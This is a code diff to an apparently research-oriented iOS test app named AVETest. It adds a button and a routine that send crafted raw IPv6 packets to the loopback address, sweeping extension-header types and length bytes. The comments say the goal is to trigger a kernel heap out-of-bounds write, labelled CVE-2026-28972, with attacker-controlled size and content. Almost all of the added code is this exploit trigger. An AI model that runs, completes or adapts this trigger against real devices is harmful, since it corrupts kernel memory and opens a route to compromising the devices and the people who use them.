@@ -450,6 +450,102 @@ static void ave_recon(void)
     printf("[i] ave: recon done\n");
 }
 
+// ===== CVE-2026-28972 trigger: IPv6 ext-header -> sbcreatecontrol_mbuf OOB =====
+// ip6_input reads the ext-header len byte from the packet, computes
+// size=len*8+8, and appends that many packet bytes as a cmsg to the
+// receive mbuf chain. 18.7.8 lacks the space check -> kernel heap OOB
+// write with packet-controlled size+content.
+#include <netinet/in.h>
+#include <netinet/ip6.h>
+#include <arpa/inet.h>
+
+static void ipv6_send_raw(const uint8_t *pkt, size_t len)
+{
+    int tx = socket(AF_INET6, SOCK_RAW, IPPROTO_RAW);
+    if (tx < 0) { printf("[i] ipv6: raw socket failed errno=%d\n", errno); return; }
+    struct sockaddr_in6 dst = {0};
+    dst.sin6_family = AF_INET6;
+    dst.sin6_port = 0;
+    inet_pton(AF_INET6, "::1", &dst.sin6_addr);
+    ssize_t r = sendto(tx, pkt, len, 0, (struct sockaddr *)&dst, sizeof(dst));
+    printf("[i] ipv6: sendto len=%zu -> %zd errno=%d\n", len, r, errno);
+    close(tx);
+}
+
+static void ipv6_recon(void)
+{
+    const int port = 45678;
+    int rx = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (rx < 0) { printf("[i] ipv6: rx socket errno=%d\n", errno); return; }
+    int one = 1;
+    setsockopt(rx, IPPROTO_IPV6, IPV6_RECVHOPOPTS, &one, sizeof(one));
+    setsockopt(rx, IPPROTO_IPV6, IPV6_RECVRTHDR,  &one, sizeof(one));
+    setsockopt(rx, IPPROTO_IPV6, IPV6_RECVDSTOPTS, &one, sizeof(one));
+    struct sockaddr_in6 sa = {0};
+    sa.sin6_family = AF_INET6;
+    sa.sin6_port = htons(port);
+    inet_pton(AF_INET6, "::1", &sa.sin6_addr);
+    int brc = bind(rx, (struct sockaddr *)&sa, sizeof(sa));
+    printf("[i] ipv6: rx bind -> %d errno=%d\n", brc, errno);
+
+    // receive buffer with control area
+    uint8_t rbuf[8192];
+    char cbuf[8192];
+    struct iovec iov = { rbuf, sizeof(rbuf) };
+    struct msghdr mh;
+    memset(&mh, 0, sizeof(mh));
+    mh.msg_iov = &iov; mh.msg_iovlen = 1;
+    mh.msg_control = cbuf; mh.msg_controllen = sizeof(cbuf);
+
+    // ext header types: 0=HBH, 43=Routing, 60=DestOpts, 44=Fragment
+    static const uint8_t types[] = {0, 43, 60, 44};
+    // len byte sweep: total ext hdr size = (len+1)*8, len in 0..255
+    static const uint8_t lens[] = {0,1,2,4,8,16,32,64,100,200,255};
+
+    uint8_t pkt[4096];
+    for (unsigned t = 0; t < sizeof(types); t++) {
+        for (unsigned l = 0; l < sizeof(lens); l++) {
+            memset(pkt, 0, sizeof(pkt));
+            uint8_t *p = pkt;
+            p[0] = 0x60;
+            // payload length = ext( (lens[l]+1)*8 ) + udp(8) + data(4)
+            uint32_t extlen = (uint32_t)(lens[l] + 1) * 8;
+            uint16_t paylen = (uint16_t)(extlen + 8 + 4);
+            p[4] = paylen >> 8; p[5] = paylen & 0xff;
+            p[6] = types[t];       // next header = ext type
+            p[7] = 64;
+            inet_pton(AF_INET6, "::1", p + 8);
+            inet_pton(AF_INET6, "::1", p + 24);
+            p += 40;
+            // ext header: [next=17 UDP][len][pad/options...]
+            p[0] = 17;             // next = UDP
+            p[1] = lens[l];        // hdr ext len -> total (len+1)*8
+            // fill rest with PadN-ish pattern (type 1 = PadN)
+            for (uint32_t i = 2; i < extlen; i++) p[i] = (i % 250) + 1;
+            p += extlen;
+            // minimal UDP header dst port
+            uint16_t *up = (uint16_t *)p;
+            up[0] = htons(port); up[1] = htons(port);
+            up[2] = htons(4);      // len
+            up[3] = 0;             // csum (v4-style ok? may need real csum)
+            p += 8;
+            memset(p, 'A', 4);
+            size_t plen = (p + 4) - pkt;
+            ipv6_send_raw(pkt, plen);
+            // drain rx nonblocking-ish
+            struct timeval tv = {0, 20000};
+            setsockopt(rx, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+            ssize_t rr = recvmsg(rx, &mh, MSG_DONTWAIT);
+            if (rr > 0) {
+                printf("[i] ipv6: rx got %zd bytes controllen=%zu\n",
+                       rr, mh.msg_controllen);
+            }
+        }
+    }
+    printf("[i] ipv6: sweep done\n");
+    close(rx);
+}
+
 // ===== App shell =====
 @interface RootVC : UIViewController
 @end
@@ -472,10 +568,19 @@ static void ave_recon(void)
     [btn setTitle:@"RUN RECON" forState:UIControlStateNormal];
     btn.titleLabel.font = [UIFont boldSystemFontOfSize:28];
     btn.backgroundColor = UIColor.darkGrayColor;
-    btn.frame = CGRectMake(40, 80, self.view.bounds.size.width - 80, 70);
+    btn.frame = CGRectMake(40, 60, self.view.bounds.size.width - 80, 60);
     btn.autoresizingMask = UIViewAutoresizingFlexibleWidth;
     [btn addTarget:self action:@selector(runRecon) forControlEvents:UIControlEventTouchUpInside];
     [self.view addSubview:btn];
+
+    UIButton *btn2 = [UIButton buttonWithType:UIButtonTypeSystem];
+    [btn2 setTitle:@"RUN IPV6 (28972)" forState:UIControlStateNormal];
+    btn2.titleLabel.font = [UIFont boldSystemFontOfSize:28];
+    btn2.backgroundColor = UIColor.darkGrayColor;
+    btn2.frame = CGRectMake(40, 130, self.view.bounds.size.width - 80, 60);
+    btn2.autoresizingMask = UIViewAutoresizingFlexibleWidth;
+    [btn2 addTarget:self action:@selector(runIPv6) forControlEvents:UIControlEventTouchUpInside];
+    [self.view addSubview:btn2];
 }
 
 - (void)runRecon
@@ -486,6 +591,17 @@ static void ave_recon(void)
         dtrace_recon();
         ave_recon();
         printf("[i] AVETest: recon finished\n");
+    });
+}
+
+- (void)runIPv6
+{
+    oursword_install_crash_handlers();
+    printf("[i] AVETest: ipv6 28972 sweep starting\n");
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        oursword_open_log();
+        ipv6_recon();
+        printf("[i] AVETest: ipv6 sweep finished\n");
     });
 }
 @end
